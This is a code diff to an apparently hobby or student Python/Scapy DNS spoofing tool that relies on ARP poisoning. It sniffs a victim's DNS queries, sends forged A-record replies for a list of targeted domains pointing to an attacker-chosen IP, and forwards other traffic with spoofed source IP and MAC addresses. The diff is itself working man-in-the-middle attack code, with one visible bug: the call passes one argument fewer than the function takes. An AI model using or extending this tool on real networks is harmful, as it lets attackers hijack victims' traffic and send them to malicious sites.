@@ -44,8 +44,18 @@ import arp_poisoning
 # Here i send the DNS resolution for IPv4 since i am sending an A record. Can also send
 # AAAA records for IPv6 but imo it is find if it stays at only A records.
 # TODO: implement a way for the user to specify only which domains to spoof.
-def dns_callback(packet, ip_to_redirect_to, victim_IP):
-    if packet.haslayer(DNS) and packet[DNS].qr == 0 and packet[IP].src == victim_IP:
+# I made a good explanation of what i plan to do in the README.md of the project.
+# There i just forward the DoT packets without considering them. FOR NOW.
+# If i have more time i will implement the brute force but no guarentees.
+def dns_callback(
+    packet, ip_to_redirect_to, victim_IP, spoof_list, who_i_pretend_to_be_IP, victim_MAC, who_i_pretend_to_be_MAC,
+):
+    if (
+        packet.haslayer(DNS)
+        and packet[DNS].qr == 0
+        and packet[IP].src == victim_IP
+        and packet[DNS].qd.qname in spoof_list
+    ):
         query = packet[DNS]
 
         response = (
@@ -65,6 +75,13 @@ def dns_callback(packet, ip_to_redirect_to, victim_IP):
 
         send(response, verbose=False)
         print("DNS response sent!")
+    else:
+        packet[IP].src = victim_IP
+        packet[Ether].src = victim_MAC
+        packet[Ether].dst = who_i_pretend_to_be_MAC
+
+        send(packet, verbose=False)
+        # TODO: redirect with impersonation
 
 
 # This works only if no DoT and no DNSSEC.
@@ -93,7 +110,12 @@ def dns_spoofing(dns_conf):
     sniff(
         filter="udp port 53",
         prn=lambda packet: dns_callback(
-            packet, dns_conf["ip_to_redirect_to"], dns_conf["victim_IP"]
+            packet,
+            dns_conf["ip_to_redirect_to"],
+            dns_conf["victim_IP"],
+            dns_conf["spoof_list"],
+            dns_conf["who_i_pretend_to_be_IP"],
+            dns_conf["victim_MAC"],
         ),
         store=0,
     )
